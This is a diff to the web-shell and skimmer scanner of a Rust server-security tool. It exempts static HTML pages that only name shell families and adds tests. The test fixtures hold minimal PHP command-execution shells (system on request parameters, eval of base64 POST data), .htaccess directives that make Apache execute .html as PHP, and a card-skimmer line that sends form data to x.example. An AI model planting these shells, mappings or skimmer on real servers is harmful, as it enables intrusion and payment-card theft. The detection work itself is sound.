@@ -83,14 +83,85 @@ pub fn scan_file(path: &str) -> Vec<&'static str> {
         return vec![];
     }
     let Ok(Some(data)) = tyrosd_core::content::read_limited(path, 2 * 1024 * 1024) else { return vec![] };
-    scan_bytes(&data, php, js)
+    let mut hits = scan_bytes(&data, php, js);
+    // 0.9.19: a static page (guide, documentation) that only names a web shell does not execute anything
+    if hits.contains(&"known_shell") && static_page(path, &data) {
+        // the weak/strong decision was made with that pattern: decide again without it
+        hits = scan_bytes_without(&data, php, js, "known_shell");
+    }
+    hits
 }
 
-pub fn scan_bytes(data: &[u8], php: bool, js: bool) -> Vec<&'static str> {
+/// 0.9.19: `.html`/`.htm` file that cannot run code: no PHP tag in the content, no further executable extension in the
+/// name (`x.php.html`: Apache's `AddHandler` runs any name with `.php` in it) and no `.htaccess` in the folder chain that
+/// lets the web server run `.html` as PHP (`AddType`/`AddHandler` with php and html/htm). Everything else keeps the
+/// full check - the web shell names are only dropped for plain pages.
+pub fn static_page(path: &str, data: &[u8]) -> bool {
+    let name = path.rsplit('/').next().unwrap_or(path).to_ascii_lowercase();
+    if !(name.ends_with(".html") || name.ends_with(".htm")) {
+        return false;
+    }
+    // extra extensions inside the name: any part after the first dot (but the last) that can run code
+    const RUN: &[&str] = &["php", "phtml", "phar", "php3", "php4", "php5", "php7", "php8", "pht", "phps", "inc", "cgi", "pl", "py", "sh", "asp", "aspx", "jsp", "shtml", "shtm"];
+    let parts: Vec<&str> = name.split('.').collect();
+    if parts.len() > 2 && parts[1..parts.len() - 1].iter().any(|p| RUN.contains(p) || p.starts_with("php")) {
+        return false;
+    }
+    let has = |needle: &[u8]| data.windows(needle.len()).any(|w| w.eq_ignore_ascii_case(needle));
+    // any `<?` (also the short tag and `<? `) counts as PHP, except the XML declaration of an XHTML page
+    let short_tag = data.windows(2).enumerate().any(|(i, w)| w == b"<?" && !xml_declaration(data, i));
+    if short_tag || has(b"<script language=\"php\"") || has(b"<script language='php'") {
+        return false;
+    }
+    !htaccess_runs_html_as_php(path)
+}
+
+/// `.htaccess` in the folder of the file or up to 6 folders above: handler/type directives that map php to html/htm. In doubt
+/// the page is checked in full: an `.htaccess` that is too large, a link, or unreadable counts as "may map".
+fn htaccess_runs_html_as_php(path: &str) -> bool {
+    let mut dir = std::path::Path::new(path).parent();
+    for _ in 0..7 {
+        let Some(d) = dir else { break };
+        let ht = d.join(".htaccess").to_string_lossy().into_owned();
+        if std::fs::symlink_metadata(&ht).is_ok() {
+            match tyrosd_core::content::read_limited(&ht, 64 * 1024) {
+                Ok(Some(t)) => {
+                    if htaccess_maps_html(&String::from_utf8_lossy(&t)) {
+                        return true;
+                    }
+                }
+                // too large, link, FIFO, read error: cannot be judged
+                _ => return true,
+            }
+        }
+        dir = d.parent();
+    }
+    false
+}
+
+/// Whole file, not line by line (`<FilesMatch "\.html$">` and `SetHandler ...php` stand on different lines): php together with
+/// htm/html outside comment lines. Over-cautious on purpose; the cost is a full check of that page.
+pub fn htaccess_maps_html(text: &str) -> bool {
+    let active: String = text.lines().map(|l| l.trim().to_ascii_lowercase()).filter(|l| !l.starts_with('#')).collect::<Vec<_>>().join("\n");
+    // php, but also server side includes (`<!--#exec-->`), CGI and any handler/filter/type mapping: all of them execute content
+    active.contains("htm") && ["php", "includes", "execcgi", "cgi", "handler", "outputfilter", "addtype"].iter().any(|k| active.contains(k))
+}
+
+/// `<?xml` followed by white space and `version` at `i` is the declaration of an XHTML page; `<?xml_get_error_code(` and
+/// the like are code
+fn xml_declaration(data: &[u8], i: usize) -> bool {
+    let Some(rest) = data.get(i + 2..) else { return false };
+    rest.len() >= 5 && rest[..3].eq_ignore_ascii_case(b"xml") && rest[3].is_ascii_whitespace() && {
+        let t: Vec<u8> = rest[4..].iter().copied().skip_while(|c| c.is_ascii_whitespace()).take(7).collect();
+        t.eq_ignore_ascii_case(b"version")
+    }
+}
+
+fn scan_bytes_without(data: &[u8], php: bool, js: bool, skip: &str) -> Vec<&'static str> {
     let mut strong = Vec::new();
     let mut weak = Vec::new();
     for r in rules() {
-        if ((php && r.php) || (js && r.js)) && r.re.is_match(data) {
+        if r.name != skip && ((php && r.php) || (js && r.js)) && r.re.is_match(data) {
             if r.strong {
                 strong.push(r.name)
             } else {
@@ -104,6 +175,10 @@ pub fn scan_bytes(data: &[u8], php: bool, js: bool) -> Vec<&'static str> {
     } else {
         vec![]
     }
+}
+
+pub fn scan_bytes(data: &[u8], php: bool, js: bool) -> Vec<&'static str> {
+    scan_bytes_without(data, php, js, "")
 }
 
 fn is_strong(name: &str) -> bool {
@@ -238,7 +313,9 @@ pub fn check(ctx: &mut Ctx) {
             }
             if !hits.is_empty() {
                 hits_total += 1;
-                let title = if js && !php { "Suspicious JavaScript code (skimmer pattern)" } else { "Suspicious PHP code (web shell pattern)" };
+                // 0.9.19: the title follows the pattern, not only the file type (a known web shell name in an .html file is no
+                // skimmer pattern)
+                let title = if js && !php && !hits.contains(&"known_shell") { "Suspicious JavaScript code (skimmer pattern)" } else { "Suspicious PHP code (web shell pattern)" };
                 // Nextcloud lists every shipped file of core and apps with its SHA-512 in a signature.json:
                 // a file matching that list is an original bundle – information only (the list itself is not
                 // verified against Nextcloud's certificate here, so the finding stays visible)
@@ -420,6 +497,67 @@ mod tests {
     fn skimmer() {
         let js = b"var s=new WebSocket('wss://x.example');s.send(JSON.stringify({cardnumber:document.forms[0].cardnumber.value}))";
         assert!(!scan_bytes(js, false, true).is_empty());
+    }
+}
+
+#[cfg(test)]
+mod static_page_tests {
+    use super::*;
+
+    fn put(dir: &std::path::Path, rel: &str, body: &str) -> String {
+        let p = dir.join(rel);
+        std::fs::create_dir_all(p.parent().unwrap()).unwrap();
+        std::fs::write(&p, body).unwrap();
+        p.to_string_lossy().into_owned()
+    }
+
+    /// 0.9.19 (real case 16.12.): a guide page that names `b374k` is no finding; the same name in code, in a PHP-tagged .html,
+    /// in a double extension or behind an `.htaccess` that runs .html as PHP still is
+    #[test]
+    fn guide_page_naming_a_web_shell_is_quiet_but_real_shells_stay() {
+        let t = tempfile::tempdir().unwrap();
+        let d = t.path();
+        let text = "<html><body><p>Known families are WSO, b374k, c99shell and FilesMan.</p></body></html>";
+        assert!(scan_file(&put(d, "guides/what-is-a-web-shell/index.html", text)).is_empty());
+        assert!(scan_file(&put(d, "guides/a.htm", text)).is_empty());
+        // real shell code: php file, php tag inside .html, double extensions (Apache AddHandler), uppercase extension
+        assert!(scan_file(&put(d, "up/s.php", "<?php /* b374k */ ?>")).contains(&"known_shell"));
+        assert!(scan_file(&put(d, "up/s.html", "<?php /* b374k */ ?>")).contains(&"known_shell"));
+        assert!(scan_file(&put(d, "up/s2.html", "<? b374k ?><?= $x ?>")).contains(&"known_shell"));
+        assert!(scan_file(&put(d, "up/x.php.html", text)).contains(&"known_shell"));
+        assert!(scan_file(&put(d, "up/x.PHTML.html", text)).contains(&"known_shell"));
+        assert!(scan_file(&put(d, "up/x.phar.htm", text)).contains(&"known_shell"));
+        assert!(scan_file(&put(d, "up/x.js", "var x='c99shell';")).contains(&"known_shell"));
+        // .htaccess that executes .html as PHP: the page is code
+        put(d, "evil/.htaccess", "# test\nAddType application/x-httpd-php .html .htm\n");
+        assert!(scan_file(&put(d, "evil/sub/index.html", text)).contains(&"known_shell"));
+        put(d, "ok/.htaccess", "# AddType application/x-httpd-php .html\nOptions -Indexes\n");
+        assert!(scan_file(&put(d, "ok/index.html", text)).is_empty(), "commented line does not count");
+        assert!(htaccess_maps_html("AddHandler application/x-httpd-php .htm") && htaccess_maps_html("SetHandler application/x-httpd-php  html"));
+        assert!(!htaccess_maps_html("AddType text/css .css\nAddHandler cgi-script .cgi"));
+        // review PoCs: short tag, multi-line handler block, oversized or linked .htaccess
+        let sc = "<? system($_REQUEST['c']); /* b374k */ ?>";
+        assert!(scan_file(&put(d, "poc/short.html", sc)).contains(&"known_shell"), "short tag is PHP");
+        put(d, "poc/blk/.htaccess", "<FilesMatch \"[.]html$\">\n  SetHandler application/x-httpd-php\n</FilesMatch>\n");
+        assert!(scan_file(&put(d, "poc/blk/index.html", text)).contains(&"known_shell"), "multi-line block");
+        put(d, "poc/big/.htaccess", &format!("{}\nAddType application/x-httpd-php .html\n", "# padding\n".repeat(8000)));
+        assert!(scan_file(&put(d, "poc/big/index.html", text)).contains(&"known_shell"), "oversized .htaccess: judge nothing");
+        put(d, "poc/real/ht", "AddType application/x-httpd-php .html\n");
+        std::fs::create_dir_all(d.join("poc/lnk")).unwrap();
+        std::os::unix::fs::symlink(d.join("poc/real/ht"), d.join("poc/lnk/.htaccess")).unwrap();
+        assert!(scan_file(&put(d, "poc/lnk/index.html", text)).contains(&"known_shell"), "linked .htaccess");
+        // review 2: SSI/CGI mappings without the word php, and code after `<?xml_`
+        put(d, "poc/ssi/.htaccess", "Options +Includes\nAddOutputFilter INCLUDES .html\n");
+        assert!(scan_file(&put(d, "poc/ssi/index.html", text)).contains(&"known_shell"), "SSI");
+        put(d, "poc/cgi/.htaccess", "AddHandler cgi-script .html\n");
+        assert!(scan_file(&put(d, "poc/cgi/index.html", text)).contains(&"known_shell"), "CGI");
+        assert!(scan_file(&put(d, "poc/xmlfn.html", "<?xml_get_error_code(); system($_GET[0]); /* b374k */ ?>")).contains(&"known_shell"));
+        assert!(scan_file(&put(d, "poc/xml2.html", "<?xml\tversion='1.0'?><p>b374k</p>")).is_empty(), "declaration with a tab");
+        // an XHTML page with an XML declaration is still a plain page
+        assert!(scan_file(&put(d, "poc/x.html", &format!("<?xml version=\"1.0\"?>{text}"))).is_empty());
+        // other patterns in a static page still count, and a web shell name does not hide them
+        let mixed = "<html><p>b374k</p><script>eval(base64_decode('x'));</script><?php eval(base64_decode($_POST['a']));";
+        assert!(!scan_file(&put(d, "m.html", mixed)).is_empty());
     }
 }
 
